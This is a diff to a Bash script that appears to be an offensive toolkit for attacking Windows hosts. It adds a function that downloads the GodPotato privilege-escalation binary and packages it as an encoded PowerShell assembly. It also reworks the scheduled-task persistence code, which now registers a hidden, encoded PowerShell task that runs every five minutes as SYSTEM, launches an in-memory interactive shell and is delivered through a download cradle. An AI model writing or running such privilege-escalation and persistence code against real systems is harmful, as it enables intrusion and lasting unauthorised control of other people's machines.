@@ -64,15 +64,6 @@ windows_escalate_strategy() {
 
 }
 
-set_windows_temp_dir() {
-    if [[ -z $temp_dir ]]; then
-        temp_dir="C:\\Windows\\Tasks"
-    fi
-    if [[ ! -z $temp_dir ]]; then
-        temp_dir="${temp_dir%\\}"
-    fi
-}
-
 create_add_user() {
     local username="$1"
     local password="$2"
@@ -517,6 +508,16 @@ perform_god_potato() {
     echo ".\god_potato.exe -cmd \"$cmd\""
 }
 
+perform_god_potato_powershell() {
+    local god_potato_url="https://github.com/BeichenDream/GodPotato/releases/download/V1.20/GodPotato-NET4.exe"
+    if [[ ! -f "god_potato.exe" ]]; then
+        echo "Downloading GodPotato..." >> $trail_log
+        wget "$god_potato_url" -O god_potato.exe >> $trail_log
+    fi
+    encode_binary "god_potato.exe"
+    create_powershell_assembly
+}
+
 perform_sigma_potato() {
     local sigma_potato_url="https://github.com/tylerdotrar/SigmaPotato/releases/download/v1.2.6/SigmaPotato.exe"
     if [[ ! -f "sigma_potato.exe" ]]; then
@@ -815,24 +816,31 @@ perform_shadowcopy() {
 
 create_windows_scheduled_task() {
     if [[ -z "$task_name" ]]; then
-        task_name="MyTask"
+        task_name="MyTask$RANDOM"
     fi
     if [[ -z "$cmd" ]]; then
-        cmd=$(get_powershell_interactive_shell)
+        create_powershell_interactive_shell_memory
     fi
     local task_command="$cmd"    
     task_command="schtasks /create /tn $task_name /tr \"$task_command\" /sc minute /mo 5 /rl highest"
     cmd="$task_command"
+    output_cmd="$task_command"
     echo "$task_command"
 }
 
 create_windows_scheduled_task_powershell() {
     if [[ -z "$task_name" ]]; then
-        task_name="MyTask"
+        task_name="MyTask$RANDOM"
     fi
     if [[ -z "$cmd" ]]; then
-        cmd=$(get_powershell_interactive_shell)
+        local encoding_type="short"
+        create_powershell_interactive_shell_memory
     fi
-
-
+    local powershell_command="\$SAction = New-ScheduledTaskAction -Execute \"powershell.exe\" -Argument \"-NoProfile -WindowStyle Hidden -EncodedCommand $cmd\";
+\$Trigger = New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 5);
+\$Principal = New-ScheduledTaskPrincipal -UserId \"NT AUTHORITY\SYSTEM\" -LogonType ServiceAccount -RunLevel Highest;
+Register-ScheduledTask -Action \$SAction -Trigger \$Trigger -Principal \$Principal -TaskName $task_name;"
+    echo "$powershell_command" > schedule_$task_name.ps1
+    output_cmd=$(generate_iwr_cradle "schedule_$task_name.ps1")
+    echo "$output_cmd"
 }
